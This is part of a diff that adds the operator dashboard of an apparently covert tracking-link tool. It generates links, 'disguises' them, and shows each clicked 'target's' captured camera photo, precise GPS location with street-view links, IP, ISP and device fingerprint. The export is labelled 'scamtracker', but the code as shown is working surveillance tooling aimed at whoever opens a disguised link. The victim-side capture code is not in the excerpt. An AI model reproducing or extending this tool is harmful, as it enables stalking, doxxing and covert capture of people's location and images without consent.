+    const row = document.getElementById('disguisedRow');
+    const el = document.getElementById('gLnkD');
+    row.style.display = 'flex';
+    el.textContent = link;
+    if (link.startsWith('http')) {
+        el.href = link;
+    } else {
+        el.removeAttribute('href');
+    }
+    toast('✅ Disguised with ' + method + '!');
+}
+
+/* ══════════════════════════════════════
+   DASHBOARD
+   ══════════════════════════════════════ */
+let allCaptures=[];
+let allLinks={};
+
+async function refreshAll(){
+    try{
+        const[capRes,lnkRes]=await Promise.all([api({action:'get_all'}),api({action:'get_links'})]);
+        allCaptures=capRes.captures||[];
+        const la=lnkRes.links||[];allLinks={};la.forEach(l=>{allLinks[l.trackingId]=l});
+        renderDash();
+    }catch(e){console.error(e)}
+}
+
+function renderDash(){
+    const groups={};
+    allCaptures.forEach(c=>{const t=c.TrackingID||c.trackingId||'?';if(!groups[t])groups[t]=[];groups[t].push(c)});
+    Object.keys(allLinks).forEach(t=>{if(!groups[t])groups[t]=[]});
+    const ids=Object.keys(groups);
+    let tv=0,tp=0,tl=0;
+    ids.forEach(id=>{groups[id].forEach(v=>{tv++;if(v.Photo||v.photo)tp++;if((v.Lat||v.lat)&&(v.Type||v.type)!=='pageload')tl++})});
+    document.getElementById('s1').textContent=ids.length;
+    document.getElementById('s2').textContent=tv;
+    document.getElementById('s3').textContent=tp;
+    document.getElementById('s4').textContent=tl;
+    const el=document.getElementById('capList');
+    if(ids.length===0){el.innerHTML='<div class="empty"><div class="ei">📡</div><h3>No data yet</h3><p style="color:#333;margin-top:6px">Generate a tracking link to get started</p></div>';return}
+    const sorted=ids.sort((a,b)=>{const aT=groups[a].length?Math.max(...groups[a].map(v=>new Date(v.Timestamp||v.ts||0).getTime())):0;const bT=groups[b].length?Math.max(...groups[b].map(v=>new Date(v.Timestamp||v.ts||0).getTime())):0;return bT-aT});
+    el.innerHTML=sorted.map(id=>{
+        const li=allLinks[id]||{label:id,created:''};
+        const visits=groups[id].sort((a,b)=>new Date(b.Timestamp||b.ts||0)-new Date(a.Timestamp||a.ts||0));
+        return `<div class="cc"><div class="ch"><div><span class="cl">${esc(li.label||id)}</span> <span class="ci">${id}</span> <span class="vc">${visits.length} visit(s)</span></div><div style="display:flex;align-items:center;gap:5px"><span class="cd">${li.created?new Date(li.created).toLocaleString():''}</span><button class="b b-no" onclick="delCap('${id}')" style="padding:2px 7px;font-size:10px">🗑️</button></div></div><div class="vw">${visits.length===0?'<p style="color:#262638;text-align:center;padding:16px">Waiting for target...</p>':visits.map(v=>rvst(v)).join('')}</div></div>`;
+    }).join('');
+}
+
+function rvst(v){
+    const g=(a,b)=>v[a]||v[b]||'';
+    const photo=g('Photo','photo'),lat=g('Lat','lat'),lng=g('Lng','lng'),acc=g('Accuracy','acc'),ip=g('IP','ip'),city=g('City','city'),region=g('Region','region'),country=g('Country','country'),isp=g('ISP','org'),ua=g('UserAgent','ua'),plat=g('Platform','platform'),lang=g('Language','lang'),scr=g('Screen','screen')||((v.sw||v.Screen||'?')+'x'+(v.sh||'')),tz=g('Timezone','tz'),cores=g('Cores','cores'),mem=g('Memory','mem'),gpu=g('GPU','gpu'),bat=g('Battery','battery'),conn=g('Connection','connType'),type=g('Type','type'),ts=g('Timestamp','ts'),touch=g('Touch','touch');
+    const hp=!!photo,hl=!!(lat&&lng&&lat!=='');
+    let bg='';
+    if(hp)bg+='<span class="bg bg-p">📸 Photo</span>';
+    if(hl)bg+='<span class="bg bg-l">📍 GPS</span>';
+    if(type==='pageload')bg+='<span class="bg bg-b">👁️ Load</span>';
+    if(type==='full_capture')bg+='<span class="bg bg-p">🔓 Full</span>';
+
+    const locTxt=hl?`${Number(lat).toFixed(6)}, ${Number(lng).toFixed(6)} (±${Math.round(acc||0)}m)`:(city?`≈ ${city}, ${region}, ${country}`:'N/A');
+
+    // Map buttons
+    let mapHTML = '';
+    if (hl) {
+        const la = Number(lat), lo = Number(lng);
+        const mid = `map_${Date.now()}_${Math.random().toString(36).substr(2,4)}`;
+        mapHTML = `
+        <div class="map-btns">
+            <a class="mb-map" href="https://www.google.com/maps?q=${la},${lo}" target="_blank">🗺️ Google Maps</a>
+            <a class="mb-sat" href="https://www.google.com/maps/@${la},${lo},18z/data=!3m1!1e1" target="_blank">🛰️ Satellite</a>
+            <a class="mb-str" href="https://www.google.com/maps/@${la},${lo},3a,75y,0h,90t/data=!3m1!1e1" target="_blank">🚶 Street View</a>
+            <a class="mb-earth" href="https://earth.google.com/web/@${la},${lo},100a,500d,35y,0h,0t,0r" target="_blank">🌍 Earth</a>
+            <a class="mb-map" href="javascript:void(0)" onclick="toggleMap('${mid}',${la},${lo})" style="background:rgba(108,126,255,0.25)">📌 Embed Map</a>
+        </div>
+        <div class="map-embed" id="${mid}">
+            <button class="map-close" onclick="document.getElementById('${mid}').style.display='none'">✕</button>
+            <div class="map-tabs">
+                <button class="active" onclick="switchMap('${mid}','map',${la},${lo},this)">🗺️ Map</button>
+                <button onclick="switchMap('${mid}','satellite',${la},${lo},this)">🛰️ Satellite</button>
+                <button onclick="switchMap('${mid}','street',${la},${lo},this)">🚶 Street View</button>
+                <button onclick="switchMap('${mid}','terrain',${la},${lo},this)">⛰️ Terrain</button>
+            </div>
+            <iframe id="${mid}_frame" src="https://maps.google.com/maps?q=${la},${lo}&z=16&output=embed" allowfullscreen loading="lazy"></iframe>
+        </div>`;
+    }
+
+    let extra='';
+    if(bat)extra+=`<div class="vi"><span class="vl">🔋 Battery</span><span class="vv">${bat}</span></div>`;
+    if(gpu)extra+=`<div class="vi"><span class="vl">🎮 GPU</span><span class="vv">${esc(gpu)}</span></div>`;
+    if(isp)extra+=`<div class="vi"><span class="vl">🏢 ISP</span><span class="vv">${esc(isp)}</span></div>`;
+    if(conn)extra+=`<div class="vi"><span class="vl">📶 Net</span><span class="vv">${conn}</span></div>`;
+
+    return `<div class="vr">
+        <div class="vp">${hp?`<img src="${photo}" onclick="event.stopPropagation();showPh(this.src)">`:'📷 No Photo'}</div>
+        <div class="vd">
+            <div style="margin-bottom:2px">${bg}</div>
+            <div class="vi"><span class="vl">⏰ Time</span><span class="vv">${ts?new Date(ts).toLocaleString():'?'}</span></div>
+            <div class="vi"><span class="vl">🌐 IP</span><span class="vv">${ip||'Unknown'}</span></div>
+            <div class="vi"><span class="vl">📍 Location</span><span class="vv">${locTxt}</span></div>
+            ${mapHTML}
+            <div class="vi"><span class="vl">🗺️ Region</span><span class="vv">${[city,region,country].filter(Boolean).join(', ')||'N/A'}</span></div>
+            <div class="vi"><span class="vl">💻 Device</span><span class="vv">${esc(plat||'?')} • ${scr} • ${cores||'?'}cores${mem?' • '+mem+'GB':''}</span></div>
+            <div class="vi"><span class="vl">🌍 Zone</span><span class="vv">${tz||'?'} • ${lang||'?'}</span></div>
+            ${extra}
+            <div class="vi"><span class="vl">🔍 UA</span><span class="vv" style="font-size:9.5px;color:#3a3a50">${esc(ua||'?')}</span></div>
+        </div>
+    </div>`;
+}
+
+// Map Functions
+function toggleMap(id, lat, lng) {
+    const el = document.getElementById(id);
+    if (el.style.display === 'block') {
+        el.style.display = 'none';
+    } else {
+        el.style.display = 'block';
+        const frame = document.getElementById(id + '_frame');
+        frame.src = `https://maps.google.com/maps?q=${lat},${lng}&z=16&output=embed`;
+    }
+}
+
+function switchMap(id, type, lat, lng, btn) {
+    const frame = document.getElementById(id + '_frame');
+    // Update active tab
+    btn.parentElement.querySelectorAll('button').forEach(b => b.classList.remove('active'));
+    btn.classList.add('active');
+
+    switch(type) {
+        case 'map':
+            frame.src = `https://maps.google.com/maps?q=${lat},${lng}&z=16&output=embed`;
+            break;
+        case 'satellite':
+            frame.src = `https://maps.google.com/maps?q=${lat},${lng}&z=18&t=k&output=embed`;
+            break;
+        case 'street':
+            frame.src = `https://www.google.com/maps/embed?pb=!4v${Date.now()}!6m8!1m7!1s!2m2!1d${lat}!2d${lng}!3f0!4f0!5f0.7820865974627469&layer=c&cbll=${lat},${lng}&cbp=12,0,,0,0`;
+            break;
+        case 'terrain':
+            frame.src = `https://maps.google.com/maps?q=${lat},${lng}&z=14&t=p&output=embed`;
+            break;
+    }
+}
+
+function showPh(src){document.getElementById('mImg').src=src;document.getElementById('pMod').classList.add('on')}
+
+async function genLink(){
+    const label=document.getElementById('lnkLbl').value.trim()||'Unnamed';
+    const id=gid();
+    const base=location.href.split('?')[0];
+    const link=base+'?t='+id;
+    try{await api({action:'save_link',trackingId:id,label:label,created:new Date().toISOString()})}catch(e){}
+    currentOrigLink=link;
+    currentDisguisedLink='';
+    document.getElementById('gLnk').href=link;
+    document.getElementById('gLnk').textContent=link;
+    document.getElementById('disguisedRow').style.display='none';
+    document.getElementById('lBan').style.display='flex';
+    document.getElementById('linkCustomizer').style.display='block';
+    document.getElementById('lnkLbl').value='';
+    renderDisguiseGrid();
+    toast('✅ Link generated! Now disguise it below ↓');
+    refreshAll();
+}
+
+function copyLnk(type){
+    const text = type === 'disguised' ? currentDisguisedLink : currentOrigLink;
+    if(!text){toast('⚠️ No link to copy');return}
+    navigator.clipboard.writeText(text).then(()=>toast('📋 Copied!')).catch(()=>{
+        const t=document.createElement('textarea');t.value=text;document.body.appendChild(t);t.select();document.execCommand('copy');document.body.removeChild(t);toast('📋 Copied!');
+    });
+}
+
+async function delCap(id){
+    if(!confirm('Delete all data for this tracking ID?'))return;
+    try{await Promise.all([api({action:'delete',trackingId:id}),api({action:'delete_link',trackingId:id})]);toast('🗑️ Deleted');refreshAll()}catch(e){toast('❌ Failed')}
+}
+async function clearAllData(){
+    if(!confirm('DELETE ALL data? Cannot undo!'))return;
+    if(!confirm('Really sure?'))return;
+    try{await api({action:'delete_all'});toast('🗑️ Cleared');refreshAll()}catch(e){toast('❌ Failed')}
+}
+function exportAll(){
+    const blob=new Blob([JSON.stringify({links:allLinks,captures:allCaptures,exported:new Date().toISOString()},null,2)],{type:'application/json'});
+    const a=document.createElement('a');a.href=URL.createObjectURL(blob);a.download='scamtracker_'+new Date().toISOString().slice(0,10)+'.json';a.click();
+    URL.revokeObjectURL(a.href);toast('📥 Exported!');
+}
+
+/* ══════════════════════════════════════
+   UTILS
+   ══════════════════════════════════════ */
+function gid(){return Math.random().toString(36).substr(2,8)}
+function esc(s){if(!s)return'';const d=document.createElement('div');d.textContent=String(s);return d.innerHTML}
+function toast(msg){const t=document.getElementById('toast');t.textContent=msg;t.classList.add('on');clearTimeout(t._t);t._t=setTimeout(()=>t.classList.remove('on'),3500)}
+init();
+</script>
+</body>
+</html>
